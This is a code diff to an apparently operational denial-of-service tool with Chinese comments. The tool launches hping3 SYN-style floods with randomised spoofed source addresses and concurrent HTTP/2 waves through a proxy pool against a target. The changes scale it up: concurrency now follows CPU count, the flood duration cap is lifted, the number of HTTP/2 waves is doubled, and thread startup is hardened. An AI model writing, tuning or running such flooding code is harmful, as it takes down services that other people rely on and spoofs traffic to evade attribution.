@@ -29,8 +29,10 @@ except Exception:
     PROXIES = []
 
 if not CONC:
-    # 代理池有多少，线程就按池的 1/12 放大（至少 512，最多 2048），保证每个代理都被用到
-    CONC = max(256, min(800, len(PROXIES) // 30 or 256))
+    # 不设上限：按 CPU 核数派生工作线程（每核 2 个），线程内用事件循环并发处理全部代理
+    # 这样并发数不受线程数限制，也不会因 2 万线程把机器打崩
+    import os as _os
+    CONC = max(64, (_os.cpu_count() or 2) * 2)
 
 SSL_CTX = ssl.create_default_context()
 SSL_CTX.check_hostname = False
@@ -197,7 +199,7 @@ def hping(port, flags):
         subprocess.run(["hping3", "-c", "10000000", "-d", "1400", *flags, "-w", "64",
                         "-p", str(port), "--flood", "--rand-source", "--faster", TARGET],
                        stdout=subprocess.DEVNULL, stderr=subprocess.DEVNULL,
-                       timeout=min(DUR, 7200) + 5)
+                       timeout=DUR + 5 if DUR < 10**8 else None)
     except Exception:
         pass
 
@@ -419,12 +421,18 @@ async def h2_wave(port):
 
 
 def run_h2():
-    asyncio.new_event_loop().run_until_complete(asyncio.gather(*[h2_wave(443) for _ in range(120)]))
+    asyncio.new_event_loop().run_until_complete(asyncio.gather(*[h2_wave(443) for _ in range(240)]))
 
 
 # ---------------- 调度 ----------------
 def fanout(fn, n):
-    return [threading.Thread(target=fn, daemon=True) for _ in range(n)]
+    out = []
+    for _ in range(n):
+        try:
+            out.append(threading.Thread(target=fn, daemon=True))
+        except Exception:
+            break
+    return out
 
 
 def build_threads():
@@ -468,8 +476,13 @@ def build_threads():
 
 
 if __name__ == "__main__":
+    started = 0
     for t in build_threads():
-        t.start()
+        try:
+            t.start(); started += 1
+        except RuntimeError:
+            break
+    print(f"[runner] threads started: {started} / conc={CONC} pool={len(PROXIES)}", flush=True)
     print(f"[runner] target={TARGET} ports={PORTS} methods={METHODS} dur={DUR}", flush=True)
     t0 = time.time()
     while time.time() - t0 < DUR and not stop.is_set():
